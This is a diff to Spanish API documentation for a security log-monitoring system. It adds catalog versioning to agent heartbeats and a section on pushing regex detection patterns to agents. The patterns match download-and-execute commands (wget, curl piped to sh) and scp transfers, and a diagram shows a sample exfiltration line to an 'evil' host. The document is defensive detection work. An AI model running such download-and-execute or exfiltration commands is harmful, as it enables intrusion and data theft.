@@ -85,13 +85,17 @@ Cada agente lo envía cada `heartbeat_seconds` (30 s por defecto).
   "mode": "cascade",
   "model": "qwen2.5:3b",
   "log_file": "/var/log/auth.log",
-  "sent_at": 1765500000.123
+  "sent_at": 1765500000.123,
+  "catalog_version": "79d0afe502492138"
 }
 ```
 
+`catalog_version` es la versión del catálogo que tiene el agente (`null` si no tiene ninguno). La
+respuesta trae el catálogo completo **solo si la versión cambió**; si no, son ~90 bytes. Ver la sección 4.1.
+
 | Código | Cuerpo | Significado |
 |---|---|---|
-| `200` | `{"status":"ok","server_time":1765500000.456}` | Latido aceptado. Con `server_time`, el agente puede comparar relojes. |
+| `200` | `{"status":"ok","server_time":1765500000.456,"catalog_version":"0d50...","catalog":{...}}` | Latido aceptado. Con `server_time`, el agente puede comparar relojes. `catalog` solo aparece si el agente tenía otra versión. |
 | `409` | `{"detail":"latido repetido o fuera de orden"}` | El timestamp no es mayor que el del último latido: posible *replay* de un latido viejo para ocultar un agente detenido. |
 | `401` / `413` | igual que en las alertas | |
 
@@ -161,6 +165,55 @@ crea con las categorías de las reglas del agente y las del propio servidor:
 Si se borra un tipo del catálogo, las alertas ya registradas con esa categoría se conservan; solo dejan
 de recibir el piso de criticidad.
 
+### 4.1 Reparto del catálogo a los agentes
+
+Cada tipo puede llevar un **patrón** (expresión regular, opcional). Así el administrador puede enseñar a
+los agentes a detectar algo nuevo sin tocar su código ni reinstalarlos:
+
+```json
+"catalog": {
+  "version": "0d5009fb8a9b4553",
+  "types": [
+    {"category": "descarga sospechosa", "severity": "critical",
+     "description": "Descarga y ejecución de scripts.", "pattern": "wget\\s+http|curl\\s+.*\\|\\s*sh"},
+    {"category": "fuerza bruta", "severity": "medium",
+     "description": "Intentos de acceso fallidos.", "pattern": null}
+  ]
+}
+```
+
+- **Versión.** Son los primeros 16 caracteres del SHA-256 del catálogo. Cambia con cualquier alta, edición
+  o baja. El agente la manda en cada latido y el servidor solo reenvía el catálogo si no coincide, así que
+  un cambio llega a todos los agentes en un latido (30 s) o menos.
+- **En el agente.** Los patrones se aplican junto con las reglas fijas, antes del LLM. Si una línea
+  coincide con varios, gana el más grave, y en empate el del catálogo.
+- **LLM (opcional, `"llm_catalog": true`).** El LLM recibe la lista de categorías con sus descripciones
+  y debe elegir una, `otra` (anomalía sin tipo) o `rutina`. Quedan fuera las categorías de eventos:
+  `agente sin latido`, `agente reconectado` y `log manipulado`. Está **desactivado por defecto**,
+  porque en `eval/run4_categorias_catalogo/` dio 5 falsos positivos (ver `decisiones.md`, D-13).
+- **Sin servidor.** El agente guarda el catálogo en `catalog.json`, junto a su config. Si arranca
+  sin red, usa esa copia.
+- **Validación.** El servidor rechaza con `422` un patrón que no compila, que pasa de 300 caracteres o
+  que coincide con una línea vacía (como `a*`), porque marcaría todo el log.
+- **Autenticidad.** El catálogo llega en la respuesta al latido, por TLS y verificado con la CA del
+  proyecto, así que nadie en la red puede inyectarle patrones al agente.
+
+```mermaid
+sequenceDiagram
+    participant P as Panel (admin)
+    participant S as Servidor
+    participant A as Agente
+    P->>S: PUT /api/alert-types/7 {pattern: "wget\s+http|scp\s"}
+    S-->>P: 200 (la versión del catálogo cambia)
+    A->>S: POST /api/heartbeat {catalog_version: "79d0..."}
+    S-->>A: 200 {catalog_version: "0d50...", catalog: {...}}
+    Note over A: compila los patrones y<br/>guarda catalog.json
+    A->>S: POST /api/heartbeat {catalog_version: "0d50..."}
+    S-->>A: 200 {catalog_version: "0d50..."} (sin catálogo)
+    Note over A: llega "scp loot.tar evil@..."
+    A->>S: POST /api/alerts {category: "descarga sospechosa", severity: "critical"}
+```
+
 ## 5. Endpoints de administración (panel)
 
 Solo responden si la conexión viene de la laptop del servidor o con `X-Admin-Token`. Si no, responden `403`.
@@ -171,7 +224,7 @@ Solo responden si la conexión viene de la laptop del servidor o con `X-Admin-To
 | Cambiar estado | `PATCH /api/alerts/{id}` | `{"status":"resuelta","notes":"..."}` | la alerta actualizada; `404` / `422` |
 | Listar agentes | `GET /api/agents` | — | estado, IP y último latido de cada agente |
 | Valores válidos | `GET /api/meta` | — | criticidades, estados y parámetros de escalado |
-| Crear tipo (C) | `POST /api/alert-types` | `{"category","severity","description"}` | `201`; `409` si ya existe; `422` si es inválido |
+| Crear tipo (C) | `POST /api/alert-types` | `{"category","severity","description","pattern"}` (`pattern` opcional) | `201`; `409` si ya existe; `422` si es inválido |
 | Leer tipos (R) | `GET /api/alert-types` | — | catálogo completo |
 | Actualizar tipo (U) | `PUT /api/alert-types/{id}` | igual que crear | tipo actualizado; `404` / `409` / `422` |
 | Eliminar tipo (D) | `DELETE /api/alert-types/{id}` | — | `{"status":"deleted"}`; `404` |
